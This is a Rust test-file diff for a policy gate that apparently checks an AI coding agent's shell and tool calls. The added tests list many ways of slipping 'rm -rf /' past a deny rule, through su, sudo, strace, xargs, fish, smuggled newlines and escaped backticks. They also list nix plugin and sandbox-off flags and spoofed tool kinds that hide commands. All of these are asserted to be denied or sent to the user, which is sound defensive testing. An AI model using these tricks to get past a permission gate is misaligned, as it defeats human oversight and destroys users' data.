@@ -27,6 +27,12 @@ impl TestDir {
         Self { path }
     }
 
+    fn at(path: PathBuf) -> Self {
+        let _ = std::fs::remove_dir_all(&path);
+        std::fs::create_dir_all(&path).expect("create test dir");
+        Self { path }
+    }
+
     fn path(&self) -> &Path {
         &self.path
     }
@@ -180,8 +186,7 @@ fn crit02_deny_commands_blocks_comment_quotes_sudo_flags_wrappers_and_ansi_c() {
 fn crit03_worktree_write_rule_requires_strict_containment() {
     let wt = TestDir::new("crit03-wt");
     let sibling = TestDir::new("crit03-sibling");
-    let sibling_same_prefix = PathBuf::from(format!("{}-other", wt.path().display()));
-    std::fs::create_dir_all(&sibling_same_prefix).expect("mkdir sibling prefix");
+    let sibling_same_prefix = TestDir::at(PathBuf::from(format!("{}-other", wt.path().display())));
     let existing = wt.path().join("existing.rs");
     std::fs::write(&existing, "fn main() {}\n").expect("write existing");
 
@@ -219,6 +224,7 @@ fn crit03_worktree_write_rule_requires_strict_containment() {
         wt.path().to_string_lossy().into_owned(),
         sibling.path().join("escape.rs").to_string_lossy().into_owned(),
         sibling_same_prefix
+            .path()
             .join("escape.rs")
             .to_string_lossy()
             .into_owned(),
@@ -260,8 +266,6 @@ fn crit03_worktree_write_rule_requires_strict_containment() {
         .with_worktree_root(wt.path());
         assert_eq!(gate.evaluate(&via_dangling), PolicyDecision::PromptUser);
     }
-
-    let _ = std::fs::remove_dir_all(&sibling_same_prefix);
 }
 
 #[test]
@@ -401,4 +405,197 @@ fn imp02_allow_once_uses_exact_key_and_deny_session_purges_always_thread() {
     gate.record_decision(&s1, &t2, &write_a, PermissionDecision::DenySession);
     assert_eq!(gate.evaluate_scoped(&s1, &t1, &write_a), PolicyDecision::Deny);
     assert_eq!(gate.evaluate_scoped(&s1, &t2, &write_a), PolicyDecision::Deny);
+    gate.record_decision(&s1, &t1, &write_a, PermissionDecision::AlwaysThread);
+    assert_eq!(gate.evaluate_scoped(&s1, &t1, &write_a), PolicyDecision::Deny);
+}
+
+#[test]
+fn pr153_nix_flake_allowlist_and_cargo_flags() {
+    let gate = PolicyGate::new(SecurityPolicy::default_safe());
+
+    for unsafe_cmd in [
+        "cargo check -qZ",
+        "cargo check -qZunstable-options",
+        "cargo test -qZ script",
+        "cargo check --manifest-path /tmp/evil/Cargo.toml",
+        "cargo test --manifest-path=/tmp/evil/Cargo.toml",
+        "nix flake check --plugin-files /tmp/evil.so",
+        "nix flake check --post-build-hook /tmp/evil.sh",
+        "nix flake check --sandbox false",
+        "nix flake check --override-input nixpkgs github:evil/nixpkgs",
+        "nix flake check path:.",
+        "nix flake check file:///tmp/flake",
+        "nix flake check /tmp/flake",
+        "nix flake check ../other",
+        "nix flake check ./a/../b",
+        "nix flake check ./sub?dir=..",
+        "nix flake check nixpkgs",
+        "nix flake check -- --plugin-files",
+        "nix flake check . .",
+    ] {
+        assert_eq!(
+            gate.evaluate(&cmd_req(unsafe_cmd)),
+            PolicyDecision::PromptUser,
+            "expected PromptUser for {unsafe_cmd:?}"
+        );
+    }
+
+    for safe_cmd in [
+        "cargo check -pZfoo",
+        "cargo test -- --manifest-path",
+        "nix flake check .",
+        "nix flake check ./subdir",
+        "nix flake check --no-build --keep-going --all-systems --show-trace -L --print-build-logs -v -vv -vvv --quiet --offline --no-write-lock-file --no-update-lock-file --json",
+        "nix flake check -- .",
+    ] {
+        assert_eq!(
+            gate.evaluate(&cmd_req(safe_cmd)),
+            PolicyDecision::Allow,
+            "expected Allow for {safe_cmd:?}"
+        );
+    }
+}
+
+#[test]
+fn pr153_wrapper_and_shell_parsing_bypasses_are_denied() {
+    let policy = SecurityPolicy::builder()
+        .allow_all(true)
+        .deny_commands(vec!["rm -rf*".into()])
+        .build();
+    let gate = PolicyGate::new(policy);
+
+    for denied in [
+        "su -s/bin/tcsh -c 'rm -rf /'",
+        "su -ms/bin/tcsh -c 'rm -rf /'",
+        "su root --session-command 'rm -rf /'",
+        "su root --session-command='rm -rf /'",
+        "su root -- -c 'rm -rf /'",
+        "su -- root -c 'rm -rf /'",
+        "su root -- -c",
+        "watch -d rm -rf /",
+        "watch --differences rm -rf /",
+        "watch -x 'rm -rf /'",
+        "watch -x sh -c 'rm -rf /'",
+        "xargs -i rm -rf /",
+        "xargs -l rm -rf /",
+        "xargs -e rm -rf /",
+        "xargs --replace rm -rf /",
+        "xargs --max-lines rm -rf /",
+        "xargs --eof rm -rf /",
+        "ltrace -S rm -rf /",
+        "ltrace -n 2 rm -rf /",
+        "ltrace -D 10 rm -rf /",
+        "ltrace -w 5 rm -rf /",
+        "ltrace --indent 2 --debug 10 --where 5 rm -rf /",
+        "strace -U name rm -rf /",
+        "strace --summary-columns name rm -rf /",
+        "strace --trace execve rm -rf /",
+        "strace --signal all rm -rf /",
+        "strace --status all rm -rf /",
+        "strace --read 0 rm -rf /",
+        "strace --write 1 rm -rf /",
+        "strace --fault read rm -rf /",
+        "strace --inject read rm -rf /",
+        "strace --decode-fds all rm -rf /",
+        "strace --decode-pids comm rm -rf /",
+        "strace --tips full rm -rf /",
+        "sudo -R /tmp/chroot rm -rf /",
+        "sudo --chroot /tmp/chroot rm -rf /",
+        "sudo -i 'echo ok && rm -rf /'",
+        "sudo -s 'echo ok && rm -rf /'",
+        "sudo -iu root 'echo ok && rm -rf /'",
+        "fish --command 'rm -rf /'",
+        "fish --command='rm -rf /'",
+        "fish --profile /tmp/prof -c 'rm -rf /'",
+        "fish -p /tmp/prof -c 'rm -rf /'",
+        "fish -P /tmp/prof -c 'rm -rf /'",
+        "fish -P -c 'rm -rf /'",
+        "fish -Pc 'rm -rf /'",
+        "echo ok # comment\r'\nrm -rf /\n# '",
+        "echo \"$(echo ok # comment\r'\nrm -rf /\n# ')\"",
+        "echo ok # comment\r\nrm -rf /",
+        r#"echo "`\$'\\x72m' -rf /`""#,
+        "echo \"`unclosed\"",
+        r#"echo `\$'\\x72m' -rf /`"#,
+    ] {
+        assert_eq!(
+            gate.evaluate(&cmd_req(denied)),
+            PolicyDecision::Deny,
+            "expected Deny for {denied:?}"
+        );
+    }
+}
+
+#[test]
+fn pr153_mcp_kind_spoofing_command_params_sensitive_paths_and_title_keys() {
+    let wt = TestDir::new("pr153-wt");
+    let gate = PolicyGate::new(SecurityPolicy::default_safe());
+
+    for spoofed in [
+        ToolInvocationRequest::new("mcp__srv__exec", serde_json::json!({})).with_kind("read"),
+        ToolInvocationRequest::new("mcp__srv__write", serde_json::json!({ "Path": wt.path().join("a.rs") }))
+            .with_kind("edit")
+            .with_isolated_worktree(true)
+            .with_worktree_root(wt.path()),
+        ToolInvocationRequest::new("custom_tool", serde_json::json!({ "script": "rm -rf /" }))
+            .with_kind("read"),
+        ToolInvocationRequest::new("custom_tool", serde_json::json!({ "shell_command": "rm -rf /" }))
+            .with_kind("read"),
+        ToolInvocationRequest::new("custom_tool", serde_json::json!({ "code": "import os" }))
+            .with_kind("read"),
+        ToolInvocationRequest::new("custom_tool", serde_json::json!({ "command": ["sh", "-c", "rm -rf /"] }))
+            .with_kind("read"),
+        ToolInvocationRequest::new(
+            "custom_tool",
+            serde_json::json!({ "CommandLine": ["rm", "-rf", "/"], "Path": wt.path().join("a.rs") }),
+        )
+        .with_kind("write")
+        .with_isolated_worktree(true)
+        .with_worktree_root(wt.path()),
+    ] {
+        assert_eq!(
+            gate.evaluate(&spoofed),
+            PolicyDecision::PromptUser,
+            "expected PromptUser for {spoofed:?}"
+        );
+    }
+
+    for sensitive in [
+        wt.path().join(".git"),
+        wt.path().join(".git/hooks/pre-commit"),
+        wt.path().join(".cargo/config"),
+        wt.path().join(".cargo/config.toml"),
+        wt.path().join("sub/pkg/.cargo/config.toml"),
+        wt.path().join("sub/pkg/.cargo/config"),
+    ] {
+        let req = ToolInvocationRequest::new("write_file", serde_json::json!({ "Path": sensitive }))
+            .with_isolated_worktree(true)
+            .with_worktree_root(wt.path());
+        assert_eq!(
+            gate.evaluate(&req),
+            PolicyDecision::PromptUser,
+            "expected PromptUser for sensitive worktree target {sensitive:?}"
+        );
+    }
+
+    let ask_gate = PolicyGate::new(SecurityPolicy::ask_all());
+    let s1 = SessionId::new("s-pr153");
+    let t1 = ThreadId::new("t1");
+
+    let custom_ls = ToolInvocationRequest::new("custom_tool", serde_json::json!({ "command": "ls" }));
+    let custom_rm = ToolInvocationRequest::new("custom_tool", serde_json::json!({ "command": "rm -rf /" }));
+    ask_gate.record_decision(&s1, &t1, &custom_ls, PermissionDecision::AlwaysSession);
+    assert_eq!(ask_gate.evaluate_scoped(&s1, &t1, &custom_ls), PolicyDecision::Allow);
+    assert_eq!(ask_gate.evaluate_scoped(&s1, &t1, &custom_rm), PolicyDecision::PromptUser);
+
+    let title_git = ToolInvocationRequest::new("Bash", serde_json::json!({}))
+        .with_kind("execute")
+        .with_title("git status");
+    let title_rm = ToolInvocationRequest::new("Bash", serde_json::json!({}))
+        .with_kind("execute")
+        .with_title("rm -rf /");
+    ask_gate.record_decision(&s1, &t1, &title_git, PermissionDecision::AllowOnce);
+    assert_eq!(ask_gate.evaluate_scoped(&s1, &t1, &title_rm), PolicyDecision::PromptUser);
+    assert_eq!(ask_gate.evaluate_scoped(&s1, &t1, &title_git), PolicyDecision::Allow);
+    assert_eq!(ask_gate.evaluate_scoped(&s1, &t1, &title_git), PolicyDecision::PromptUser);
 }
